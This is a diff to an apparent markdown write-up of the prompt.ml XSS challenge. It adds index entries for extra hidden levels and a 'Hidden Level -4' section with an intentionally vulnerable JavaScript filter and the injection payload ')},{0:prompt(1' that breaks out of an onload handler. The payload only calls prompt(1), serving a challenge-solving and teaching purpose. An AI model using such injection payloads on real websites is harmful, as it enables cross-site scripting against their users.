@@ -20,7 +20,10 @@ A complex 16-Level XSS Challenge, held in summer 2014 (+1 Hidden Level)
 * [Level 13](#level-13)
 * [Level 14](#level-14)
 * [Level 15](#level-15)
-* [Hidden Level](#hidden-level)
+* [Hidden Level -1](#hidden-level-1)
+* [Hidden Level -2](#hidden-level-2)
+* [Hidden Level -3](#hidden-level-3)
+* [Hidden Level -4](#hidden-level-4)
 
 ## Rules
 * Call `prompt(1)` to win!
@@ -868,7 +871,7 @@ No additional background info here, the challenge is a classic puzzle. The short
 
 » [Top](#index)
  
-## [Hidden Level]
+## [Hidden Level -1]
 To conclude the challenge @filedescriptor placed a hidden level. At first glance, because of the [history API], it seems an `HTML5` challenge but it is not. The goal is to break the conditional statement and, of course, call `prompt(1)`. Furthermore, there is a simple but really effective filter to bypass:
 
 * `}` and `<` are denied
@@ -949,6 +952,32 @@ http://statichtml.com/2011/spidermonkey-function-hoisting.html.
 
 [history API]: http://www.whatwg.org/specs/web-apps/current-work/multipage/history.html
 
+» [Top](#index)
+ 
+## [Hidden Level -4]
+This level poses a seemingly impossible challenge, a challenge, that can often be found in real-life injections as well. And a challenge, that seems related to the hidden level "-1". We can inject into an existing `onload` event attribute, but we cannot escape the attribute and create new attributes. 
+
+Prior to our injection, other code needs to be executed. Code, that produces an error and therefore blocks our own injection. And now what?
+
+### Code
+```javascript
+function escape(input) {
+    // You know the rules and so do I
+    input = input.replace(/"/g, '');
+
+    return '<body onload="think.out.of.the.box(' + input + ')">';
+} 
+```
+
+### Solution
+```javascript
+)},{0:prompt(1
+```
+
+### Background Info
+
+TBD
+
 [Level 0]: http://prompt.ml/0
 [Level 1]: http://prompt.ml/1
 [Level 2]: http://prompt.ml/2
@@ -965,4 +994,7 @@ http://statichtml.com/2011/spidermonkey-function-hoisting.html.
 [Level 13]: http://prompt.ml/13
 [Level 14]: http://prompt.ml/14
 [Level 15]: http://prompt.ml/15
-[Hidden Level]: http://prompt.ml/-1
+[Hidden Level -1]: http://prompt.ml/-1
+[Hidden Level -2]: http://prompt.ml/-2
+[Hidden Level -3]: http://prompt.ml/-3
+[Hidden Level -4]: http://prompt.ml/-4
